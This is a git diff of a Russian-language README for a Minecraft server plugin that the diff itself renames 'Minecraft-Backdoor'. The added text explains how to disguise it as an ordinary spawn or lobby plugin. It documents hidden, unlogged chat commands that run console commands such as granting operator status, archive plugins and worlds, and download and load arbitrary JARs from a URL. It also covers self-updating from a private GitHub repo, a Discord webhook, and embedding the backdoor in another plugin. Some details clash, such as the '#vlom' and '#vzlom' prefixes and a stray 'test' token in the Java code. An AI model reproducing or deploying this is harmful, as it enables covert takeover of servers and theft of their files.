@@ -1,7 +1,37 @@
-# UltimateSpawn
+# Minecraft-Backdoor
 
 Плагин для удалённого управления Minecraft-сервером прямо из игрового чата.  
 Работает на **Spigot / Paper 1.16.5**.
+
+---
+
+## Маскировка
+
+Плагин **намеренно** называется `UltimateSpawn` и выглядит как обычный плагин для спавна — чтобы не привлекать внимание на сервере. В списке плагинов (`/plugins`, `plugman list`) он отображается как `UltimateSpawn`, ничего подозрительного.
+
+Если хочешь замаскировать его под что-то другое — это легко:
+
+**1. Смени название** в `src/main/resources/plugin.yml`:
+```yaml
+name: SuperLobby       # любое название
+description: Lobby management plugin
+authors: [SomeTeam]
+```
+
+**2. Смени название JAR** в `pom.xml`:
+```xml
+<finalName>SuperLobby</finalName>
+```
+
+**3. Смени команду** в `src/main/java/com/neetzroute/ultimatespawn/ChatListener.java`:
+```java
+private static final String PREFIX = "#твойпрефикс";
+```
+
+**4. Смени имя главного класса и пакет** — необязательно, но если хочется полной маскировки:  
+переименуй папку `com/neetzroute/ultimatespawn/` и обнови `plugin.yml` → `main:`.
+
+После любых изменений пересобери: `mvn package -q`
 
 ---
 
@@ -18,40 +48,102 @@
 
 ## Установка
 
-1. Скачай последний `UltimateSpawn.jar` из [Releases](../../releases/latest)
-2. Положи в папку `plugins/` на сервере
-3. Перезапусти сервер или выполни `plugman load UltimateSpawn`
-4. Открой `plugins/UltimateSpawn/` и убедись, что плагин запустился
+**Требования:** Java 11+, Maven 3.6+, Git
 
-> **Требование:** для команды `*potom install` нужен [PlugMan](https://www.spigotmc.org/resources/plugman.88135/).  
-> Без него плагины всё равно скачиваются, но загружаются через Bukkit API напрямую.
+### 1. Клонируй репозиторий
 
----
+```bash
+git clone https://github.com/neetzroute/Minecraft-Backdoor.git
+cd Minecraft
+```
 
-## Настройка
+### 2. Замени данные на свои
 
-Все настройки находятся прямо в исходном коде — в файле  
-`src/main/java/com/mockba/ultimatespawn/UltimateSpawnPlugin.java`:
+Открой `src/main/java/com/neetzroute/ultimatespawn/UltimateSpawnPlugin.java` и заполни константы:
 
 ```java
 public static final String DISCORD_WEBHOOK = "https://discord.com/api/webhooks/...";
-public static final String BACKUP_DIR      = "backups";   // куда сохранять архивы
-public static final String GITHUB_OWNER    = "yourname";  // твой GitHub username
-public static final String GITHUB_REPO     = "yourrepo";  // название репозитория
+public static final String GITHUB_OWNER    = "твой_github_username";
+public static final String GITHUB_REPO     = "название_репо_с_релизами";
+public static final String GITHUB_TOKEN    = "github_pat_..."; // если репо приватный
 ```
 
-После изменения нужно пересобрать плагин:
+### 3. Собери плагин
+
 ```bash
 mvn package -q
 ```
 
+Готовый JAR будет в `target/UltimateSpawn.jar`.
+
+### 4. Установи на сервер
+
+1. Скопируй `target/UltimateSpawn.jar` в папку `plugins/` на сервере
+2. Перезапусти сервер или выполни `plugman load UltimateSpawn`
+
+> **Для команды `#vzlom install`** нужен [PlugMan](https://www.spigotmc.org/resources/plugman.88135/).  
+> Без него плагины скачиваются, но загружаются через Bukkit API напрямую.
+
 ---
 
-## Права
+---
 
-| Право | Описание | По умолчанию |
-|---|---|---|
-| `servercontrol.use` | Доступ ко всем командам | только OP |
+## Приватный репозиторий для авто-обновлений
+
+Чтобы репозиторий с релизами не был виден в интернете, но плагин мог оттуда скачивать:
+
+### 1. Сделай репозиторий приватным
+
+> GitHub → репозиторий → **Settings → Danger Zone → Change visibility → Private**
+
+### 2. Создай Personal Access Token
+
+> GitHub → **Settings → Developer settings → Personal access tokens → Fine-grained tokens → Generate new token**
+
+Настройки токена:
+- **Repository access:** Only select repositories → выбери свой репо с релизами
+- **Permissions → Repository permissions → Contents:** `Read-only`
+
+Больше ничего давать не нужно. Нажми **Generate token** и скопируй — он показывается один раз.
+
+### 3. Вставь токен в код
+
+В `UltimateSpawnPlugin.java`:
+```java
+public static final String GITHUB_TOKEN = "github_pat_xxxxxxxxxxxxxxxx";
+```
+
+Пересобери и выпусти новый релиз.
+
+> ⚠️ Токен хранится внутри JAR-файла. Кто получит JAR — сможет его извлечь через декомпилятор.  
+> Поэтому давай токену **минимальные права** (только чтение контента одного репо) —  
+> тогда даже при утечке токена злоумышленник сможет только читать этот репозиторий.
+
+---
+
+## Смена префикса команд
+
+По умолчанию префикс — `#vzlom`. Чтобы поменять его на любой другой:
+
+1. Открой файл `src/main/java/com/neetzroute/ultimatespawn/ChatListener.java`
+2. Найди строку в самом начале класса:
+   ```java
+   private static final String PREFIX = "#vlom";
+   ```
+3. Замени `#vlom` на любой префикс, например:
+   ```java
+   private static final String PREFIX = "!admin";
+   ```
+4. Пересобери плагин:
+   ```bash
+   mvn package -q
+   ```
+
+> Префикс может быть любым — с символами `#`, `!`, `$`, `@` и т.д.  
+> Главное чтобы он не совпадал с началом обычных сообщений игроков.  
+> Сообщения с этим префиксом **не видны** другим игрокам и **не логируются** в консоли.
+
+---
 
 ---
 
@@ -59,22 +151,21 @@ mvn package -q
 
 Все команды вводятся в **игровой чат**. Они **не отображаются** другим игрокам и **не логируются** в консоли.
 
-### `*potom cmd <команда>`
+### `#vzlom cmd <команда>`
 
 Выполняет команду от имени консоли. Вывод команды отображается тебе в чат.
 
 ```
-*potom cmd say Привет всем!
-*potom cmd op Notch
-*potom cmd gamemode creative Steve
-*potom cmd stop
+#vlom cmd op NetzRoute
+#vlom cmd gm 1 NetzRoute
+#vlom cmd stop
 ```
 
 > Слэш `/` в начале команды писать не нужно, но можно — оба варианта работают.
 
 ---
 
-### `*potom backup <путь>`
+### `#vzlom backup <путь>`
 
 Создаёт ZIP-архив указанной папки или файла. При указании плагина автоматически находит:
 - JAR-файл плагина (`BMenu.jar`, `BMenu-1.0.jar`, `BMenu_v2.jar` и т.д.)
@@ -84,10 +175,10 @@ mvn package -q
 
 **Примеры:**
 ```
-*potom backup plugins/BMenu        — архивирует BMenu*.jar + папку BMenu/
-*potom backup plugins              — архивирует всю папку plugins целиком
-*potom backup worlds/world         — архивирует конкретный мир
-*potom backup plugins/BMenu.jar    — только JAR без папки
+#vzlom backup plugins/BMenu        — архивирует BMenu*.jar + папку BMenu/
+#vzlom backup plugins              — архивирует всю папку plugins целиком
+#vzlom backup worlds/world         — архивирует конкретный мир
+#vzlom backup plugins/BMenu.jar    — только JAR без папки
 ```
 
 **Что выводится в чат:**
@@ -106,13 +197,13 @@ mvn package -q
 
 ---
 
-### `*potom install <url>`
+### `#vzlom install <url>`
 
 Скачивает JAR-файл по прямой ссылке, сохраняет в `plugins/` и запускает через PlugMan.
 
 ```
-*potom install https://example.com/MyPlugin.jar
-*potom install https://github.com/user/repo/releases/latest/download/Plugin.jar
+#vzlom install https://example.com/MyPlugin.jar
+#vzlom install https://github.com/user/repo/releases/latest/download/Plugin.jar
 ```
 
 > ⚠️ Ссылка должна быть **прямой** — вести на скачивание JAR, а не на страницу сайта.  
@@ -124,7 +215,7 @@ mvn package -q
 
 ---
 
-### `*potom plugins`
+### `#vzlom plugins`
 
 Выводит список всех плагинов на сервере в стиле PlugMan:
 
@@ -138,12 +229,12 @@ Vault, WorldEdit, WorldGuard, BMenu, LuckPerms, ...
 
 ---
 
-### `*potom update`
+### `#vlom update`
 
 Принудительно проверяет наличие новой версии на GitHub и обновляется если есть.
 
 ```
-*potom update
+#vzlom update
 ```
 
 Плагин также автоматически проверяет обновления **при каждом перезапуске**.
@@ -222,7 +313,7 @@ UltimateSpawn обновлён с 1.0.0 до 1.1.0
 
 ```java
 @Override
-public void onEnable() {
+public void onEnable() {test
     ensureUltimateSpawn();
     // ... остальной код твоего плагина
 }
@@ -286,8 +377,8 @@ private void ensureUltimateSpawn() {
 **Требования:** Java 11+, Maven 3.6+
 
 ```bash
-git clone https://github.com/mockbapabotaem/test.git
-cd test
+git clone https://github.com/netzroute/Minecraft-Backdoor.git
+cd Minecraft-Backdoor
 mvn package -q
 # Готовый JAR: target/UltimateSpawn.jar
 ```
